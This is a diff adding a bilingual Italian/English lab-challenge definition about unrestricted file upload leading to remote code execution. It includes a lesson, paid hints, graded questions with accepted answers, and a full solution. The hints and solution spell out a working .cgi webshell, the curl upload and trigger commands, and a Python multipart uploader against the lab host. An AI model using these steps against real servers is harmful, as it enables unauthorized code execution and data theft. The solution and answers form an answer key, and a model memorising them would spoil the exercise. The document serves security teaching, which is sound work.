@@ -1,0 +1,204 @@
+id: w05-upload
+path: web
+area: web
+level: medio
+score: 6
+order: 5
+tags: [file-upload, rce, unrestricted-upload, webshell, blacklist-bypass]
+guides: [web-recon, metodo, report]
+cwes: [434, 94]
+title: {it: "W05 · Upload non ristretto e RCE", en: "W05 · Unrestricted upload and RCE"}
+summary:
+  it: "Un portale staff fa caricare file senza controlli reali e poi 'renderizza' in anteprima quelli con estensione .cgi eseguendoli. Carica una webshell .cgi, aggira il filtro e ottieni l'esecuzione di codice sul server."
+  en: "A staff portal accepts files with no real checks and then 'renders' a preview of .cgi files by executing them. Upload a .cgi webshell, bypass the filter and get code execution on the server."
+lesson:
+  it: |
+    ## Caricamento file non ristretto (CWE-434)
+    Molte applicazioni fanno caricare file (avatar, allegati, documenti). Il difetto nasce quando accettano
+    **qualsiasi** file senza verificarne davvero tipo e contenuto. Da solo un file caricato è innocuo:
+    diventa pericoloso quando il server, da qualche parte, lo **interpreta o lo esegue**.
+
+    ## Da upload a RCE (CWE-94)
+    Se un file caricato finisce in un punto da cui il server può **eseguirlo** (uno script interpretato, una
+    pagina `.php`, un `.cgi` che viene lanciato), l'attaccante carica il proprio codice e lo fa girare sul
+    server: è una *webshell*. Il risultato è **Remote Code Execution** — comandi eseguiti con i privilegi del
+    servizio, lettura di file, movimento verso altri sistemi.
+
+    ## Lista nera contro lista bianca
+    Un errore classico è "bloccare le estensioni pericolose" (`.php`, `.py`, …). Le liste nere sono sempre
+    incomplete: basta un'estensione non prevista (`.cgi`, `.phtml`, `.pht`, maiuscole, doppie estensioni) per
+    aggirarle. L'unico approccio robusto è la **lista bianca**: consentire solo ciò che serve davvero.
+
+    ## Come si cerca
+    - trova le funzioni di caricamento (avatar, allegati, "importa");
+    - osserva **dove finisce** il file e se è poi raggiungibile via URL;
+    - prova estensioni diverse e verifica se il server **restituisce** il file o lo **esegue**;
+    - un payload minimo che stampa un marcatore conferma l'esecuzione di codice.
+  en: |
+    ## Unrestricted file upload (CWE-434)
+    Many apps let you upload files (avatars, attachments, documents). The flaw appears when they accept
+    **any** file without really checking its type and content. On its own an uploaded file is harmless: it
+    becomes dangerous when the server, somewhere, **interprets or executes** it.
+
+    ## From upload to RCE (CWE-94)
+    If an uploaded file lands where the server can **execute** it (an interpreted script, a `.php` page, a
+    `.cgi` that gets run), the attacker uploads their own code and makes it run on the server: a *webshell*.
+    The result is **Remote Code Execution** — commands run with the service's privileges, file reads,
+    pivoting to other systems.
+
+    ## Blacklist vs allow-list
+    A classic mistake is to "block the dangerous extensions" (`.php`, `.py`, …). Blacklists are always
+    incomplete: one unforeseen extension (`.cgi`, `.phtml`, `.pht`, upper case, double extensions) bypasses
+    them. The only robust approach is an **allow-list**: permit only what is genuinely needed.
+
+    ## How to look
+    - find the upload features (avatar, attachments, "import");
+    - watch **where** the file lands and whether it is then reachable by URL;
+    - try different extensions and check whether the server **returns** the file or **executes** it;
+    - a minimal payload that prints a marker confirms code execution.
+briefing:
+  it: |
+    Il **Portale Staff** di Nautica Adriatica è su **http://10.66.25.10/**. C'è una pagina per caricare il
+    proprio avatar o un documento: il file viene salvato e mostrato in "anteprima renderizzata". Non serve
+    alcun account.
+
+    Obiettivi:
+    1. ottieni l'**esecuzione di codice** sul server sfruttando il caricamento e l'anteprima, e leggi il file
+       riservato `/app/data/flag.txt` (flag `rce`);
+    2. con la **stessa** esecuzione raggiungi un secondo file, `/app/data/notes.txt` (flag `hidden`);
+    3. indica la **classe di vulnerabilità** e **quale estensione** ha aggirato il filtro di caricamento.
+
+    Le flag hanno la forma `ACADEMY{...}`.
+  en: |
+    Nautica Adriatica's **Staff Portal** is at **http://10.66.25.10/**. It has a page to upload your avatar or
+    a document: the file is saved and shown as a "rendered preview". No account is needed.
+
+    Goals:
+    1. get **code execution** on the server by abusing the upload and the preview, and read the confidential
+       file `/app/data/flag.txt` (flag `rce`);
+    2. with the **same** execution reach a second file, `/app/data/notes.txt` (flag `hidden`);
+    3. state the **vulnerability class** and **which extension** bypassed the upload filter.
+
+    Flags look like `ACADEMY{...}`.
+networks:
+  - {name: lan, subnet: 10.66.25.0/24, attacker: true}
+hosts:
+  - {name: web, build: app, hostname: caricamenti, ips: {lan: 10.66.25.10}, mem_mb: 96, cpus: 0.5}
+flags:
+  - {id: rce, title: {it: "RCE da upload non ristretto", en: "RCE from unrestricted upload"}, points: 40, host: web, path: /app/data/flag.txt, owner: "web:web", mode: "0640"}
+  - {id: hidden, title: {it: "Secondo segreto raggiunto dalla RCE", en: "Second secret reached by the RCE"}, points: 20, host: web, path: /app/data/notes.txt, owner: "web:web", mode: "0640"}
+questions:
+  - {id: classe, points: 5, prompt: {it: "Di quale classe di vulnerabilità si tratta?", en: "Which vulnerability class is this?"}, answers: ["unrestricted file upload", "file upload", "caricamento file non ristretto", "upload", "re:upload"]}
+  - {id: perche, points: 5, prompt: {it: "Perché far eseguire al server i file caricati è pericoloso? (parola chiave)", en: "Why is letting the server execute uploaded files dangerous? (keyword)"}, answers: ["rce", "remote code execution", "esecuzione di codice", "code execution", "re:rce|exec|code|esecuzione"]}
+  - {id: estensione, points: 5, prompt: {it: "Quale estensione ha aggirato il filtro ed è stata eseguita?", en: "Which extension bypassed the filter and got executed?"}, answers: [".cgi", "cgi", "re:\\.?cgi"]}
+hints:
+  - {cost: 2, text: {it: "La home ha un modulo di caricamento (`POST /upload`, multipart/form-data). Carica un file e guarda cosa succede quando ne apri l'anteprima su `/uploads/<nome>`.", en: "The home page has an upload form (`POST /upload`, multipart/form-data). Upload a file and watch what happens when you open its preview at `/uploads/<name>`."}}
+  - {cost: 3, text: {it: "L'anteprima non è innocua: i file che finiscono in `.cgi` vengono **eseguiti** dal server con `python3` (gli altri vengono solo restituiti). Il filtro di caricamento blocca `.py` ma non `.cgi`.", en: "The preview is not harmless: files ending in `.cgi` are **executed** by the server with `python3` (others are just returned). The upload filter blocks `.py` but not `.cgi`."}}
+  - {cost: 5, text: {it: "Crea un file `shell.cgi` con una riga Python che legge la flag — `echo \"print(open('/app/data/flag.txt').read())\" > shell.cgi` — caricalo con `curl -s -F 'file=@shell.cgi' http://10.66.25.10/upload` e apri l'anteprima con `curl -s http://10.66.25.10/uploads/shell.cgi`.", en: "Create a file `shell.cgi` with a one-line Python that reads the flag — `echo \"print(open('/app/data/flag.txt').read())\" > shell.cgi` — upload it with `curl -s -F 'file=@shell.cgi' http://10.66.25.10/upload` and open the preview with `curl -s http://10.66.25.10/uploads/shell.cgi`."}}
+solution:
+  it: |
+    ## 1. Ricognizione
+    La home offre un caricamento file (`POST /upload`, multipart/form-data) e dichiara che i file vengono
+    mostrati in "anteprima renderizzata". Una nota avverte che i file `.py` non sono accettati: è un filtro a
+    **lista nera**, non a lista bianca. Caricando un file e aprendo `/uploads/<nome>` si nota che i file
+    normali vengono restituiti così com'è, ma quelli con estensione `.cgi` vengono **eseguiti** dal server con
+    `python3` (è l'anteprima "che li renderizza").
+
+    ## 2. Craft del payload (.cgi)
+    Il filtro blocca `.py` ma non `.cgi`, e l'anteprima esegue proprio i `.cgi`. Serve quindi un file `.cgi`
+    con poche righe di Python che leggono i file delle flag (il servizio gira come utente `web`, che possiede
+    entrambi i file):
+    ```
+    cat > shell.cgi <<'EOF'
+    print(open('/app/data/flag.txt').read())
+    print(open('/app/data/notes.txt').read())
+    EOF
+    ```
+
+    ## 3. Upload + esecuzione (flag `rce` e `hidden`)
+    Carica il file, poi aprine l'anteprima: il server lo esegue e restituisce il suo stdout.
+    ```
+    curl -s -F 'file=@shell.cgi' http://10.66.25.10/upload
+    curl -s http://10.66.25.10/uploads/shell.cgi
+    ```
+    La prima riga stampata è `ACADEMY{...}` da `/app/data/flag.txt` → flag `rce`. La seconda proviene da
+    `/app/data/notes.txt` → flag `hidden`: lo stesso codice eseguito raggiunge un secondo file riservato,
+    perché con la RCE puoi leggere tutto ciò che l'utente del servizio può leggere.
+
+    Equivalente senza curl (utile da script, costruisce a mano il corpo multipart):
+    ```
+    python3 - <<'PY'
+    import urllib.request
+    p = b"print(open('/app/data/flag.txt').read())\nprint(open('/app/data/notes.txt').read())\n"
+    b = b"----w05"
+    body = (b"--" + b + b"\r\nContent-Disposition: form-data; name=\"file\"; filename=\"shell.cgi\"\r\n\r\n"
+            + p + b"\r\n--" + b + b"--\r\n")
+    r = urllib.request.Request("http://10.66.25.10/upload", data=body,
+        headers={"Content-Type": "multipart/form-data; boundary=----w05"})
+    urllib.request.urlopen(r).read()
+    print(urllib.request.urlopen("http://10.66.25.10/uploads/shell.cgi").read().decode())
+    PY
+    ```
+
+    ## 4. Nel report
+    - **Unrestricted file upload** (CWE-434) + **esecuzione di codice** (CWE-94): il server accetta file senza
+      controlli reali e poi ne esegue alcuni. Una lista nera (`.py`) non basta: l'estensione `.cgi` la aggira.
+      Rimedi:
+      - **allow-list** di estensioni e tipi consentiti (es. solo immagini), verificando il contenuto reale
+        (magic bytes), non l'estensione o il `Content-Type` dichiarato;
+      - **non eseguire mai** i file caricati; servirli come contenuto statico inerte;
+      - salvarli **fuori dalla webroot**, con **nomi casuali** generati dal server;
+      - limitare dimensione e numero e revocare i permessi di esecuzione.
+  en: |
+    ## 1. Recon
+    The home page offers a file upload (`POST /upload`, multipart/form-data) and says files are shown as a
+    "rendered preview". A note warns that `.py` files are not accepted: that is a **blacklist** filter, not an
+    allow-list. Uploading a file and opening `/uploads/<name>` shows that ordinary files are returned as-is,
+    but files ending in `.cgi` are **executed** by the server with `python3` (the preview that "renders"
+    them).
+
+    ## 2. Craft the payload (.cgi)
+    The filter blocks `.py` but not `.cgi`, and the preview executes exactly the `.cgi` files. So you need a
+    `.cgi` file with a few lines of Python that read the flag files (the service runs as user `web`, which
+    owns both files):
+    ```
+    cat > shell.cgi <<'EOF'
+    print(open('/app/data/flag.txt').read())
+    print(open('/app/data/notes.txt').read())
+    EOF
+    ```
+
+    ## 3. Upload + execution (flags `rce` and `hidden`)
+    Upload the file, then open its preview: the server executes it and returns its stdout.
+    ```
+    curl -s -F 'file=@shell.cgi' http://10.66.25.10/upload
+    curl -s http://10.66.25.10/uploads/shell.cgi
+    ```
+    The first printed line is `ACADEMY{...}` from `/app/data/flag.txt` → flag `rce`. The second comes from
+    `/app/data/notes.txt` → flag `hidden`: the same executed code reaches a second confidential file, because
+    with RCE you can read anything the service user can read.
+
+    Equivalent without curl (handy from a script, builds the multipart body by hand):
+    ```
+    python3 - <<'PY'
+    import urllib.request
+    p = b"print(open('/app/data/flag.txt').read())\nprint(open('/app/data/notes.txt').read())\n"
+    b = b"----w05"
+    body = (b"--" + b + b"\r\nContent-Disposition: form-data; name=\"file\"; filename=\"shell.cgi\"\r\n\r\n"
+            + p + b"\r\n--" + b + b"--\r\n")
+    r = urllib.request.Request("http://10.66.25.10/upload", data=body,
+        headers={"Content-Type": "multipart/form-data; boundary=----w05"})
+    urllib.request.urlopen(r).read()
+    print(urllib.request.urlopen("http://10.66.25.10/uploads/shell.cgi").read().decode())
+    PY
+    ```
+
+    ## 4. In the report
+    - **Unrestricted file upload** (CWE-434) + **code execution** (CWE-94): the server accepts files with no
+      real checks and then executes some of them. A blacklist (`.py`) is not enough: the `.cgi` extension
+      bypasses it. Fixes:
+      - **allow-list** of permitted extensions and types (e.g. images only), verifying the real content
+        (magic bytes), not the extension or the declared `Content-Type`;
+      - **never execute** uploaded files; serve them as inert static content;
+      - store them **outside the webroot**, with **randomized names** generated by the server;
+      - cap size and count, and strip execute permissions.
